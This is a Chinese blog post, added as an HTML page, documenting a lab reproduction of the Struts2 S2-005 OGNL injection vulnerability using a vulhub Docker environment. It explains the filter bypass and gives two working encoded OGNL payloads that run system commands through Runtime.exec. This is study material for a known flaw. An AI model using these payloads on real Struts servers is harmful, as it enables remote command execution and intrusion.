@@ -1,0 +1,51 @@
+<!doctype html>
+<html lang="zh-CN">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>漏洞复现学习（s2-005） - VernonFY</title>
+<link rel="stylesheet" href="../style.css">
+</head>
+<body>
+<div class="wrap">
+<header class="site">
+<h1><a href="../index.html">VernonFY</a></h1>
+<p>笔记与心得</p>
+<nav><a href="../index.html">首页</a><a href="../attack-map/index.html">全球黑客攻击动态</a></nav>
+</header>
+<article class="post"><h1>漏洞复现学习（s2-005）</h1><div class="meta">2022-04-09<span class="tag">渗透测试</span><span class="tag">漏洞复现</span><span class="tag">struts2</span></div><h2>Struts2漏洞S2-005复现笔记</h2>
+<h2>S2-005复现漏洞原理</h2>
+<pre><code class="language-text">s2-005漏洞的起源源于S2-003(受影响版本: 低于Struts 2.0.12)，struts2会将http的每个参数名解析为OGNL语句执行(可理解为java代码)。OGNL表达式通过#来访问struts的对象，struts框架通过过滤#字符防止安全问题，然而通过unicode编码(\u0023)或8进制(\43)即绕过了安全限制，对于S2-003漏洞，官方通过增加安全配置(禁止静态方法调用和类方法执行等)来修补，但是安全配置被绕过再次导致了漏洞，攻击者可以利用OGNL表达式将这2个选项打开
+</code></pre>
+<p>影响版本：Struts 2.0.0-2.1.8.1</p>
+<h2>漏洞搭建</h2>
+<pre><code>https://github.com/vulhub/vulhub/tree/master/struts2/s2-005
+</code></pre>
+<p>运行以下命令启动环境</p>
+<pre><code>docker-compose build
+docker-compose up -d
+</code></pre>
+<p>搭建成功：</p>
+<p class="img-note">（图片：原外链图床 / 本地路径图片已移除）</p>
+
+<h2>构建poc</h2>
+<p>使用抓包工具burp suite，修改数据包插入poc</p>
+<pre><code class="language-poc">(%27%5cu0023_memberAccess[%5c%27allowStaticMethodAccess%5c%27]%27)(vaaa)=true&amp;(aaaa)((%27%5cu0023context[%5c%27xwork.MethodAccessor.denyMethodExecution%5c%27]%5cu003d%5cu0023vccc%27)(%5cu0023vccc%5cu003dnew%20java.lang.Boolean(%22false%22)))&amp;(asdf)(('%5cu0023rt.exec(%22touch@/tmp/success%22.split(%22@%22))')(%5cu0023rt%5cu003d@java.lang.Runtime@getRuntime()))=1
+</code></pre>
+<p class="img-note">（图片：原外链图床 / 本地路径图片已移除）</p>
+
+<p><strong>Poc2：</strong></p>
+<pre><code>?%27%2B%28%23_memberAccess%5B%22allowStaticMethodAccess%22%5D%3Dtrue%2C%23context%5B%22xwork.MethodAccessor.denyMethodExecution%22%5D%3Dfalse%2C%40org.apache.commons.io.IOUtils%40toString%28%40java.lang.Runtime%40getRuntime%28%29.exec%28%27id%27%29.getInputStream%28%29%29%29%2B%27
+</code></pre>
+<p class="img-note">（图片：原外链图床 / 本地路径图片已移除）</p>
+
+<h2>查看数据连接状态</h2>
+<p>命令：</p>
+<pre><code>docker exec -it c25543ef6c4c /bin/bash
+</code></pre>
+<p>ls /tmp</p>
+<p class="img-note">（图片：原外链图床 / 本地路径图片已移除）</p><p><a href="../index.html">&larr; 返回首页</a> · <a href="../attack-map/index.html">全球黑客攻击动态</a></p></article>
+<footer class="site">VernonFY · <a href="https://vernonfy.github.io/">vernonfy.github.io</a></footer>
+</div>
+</body>
+</html>
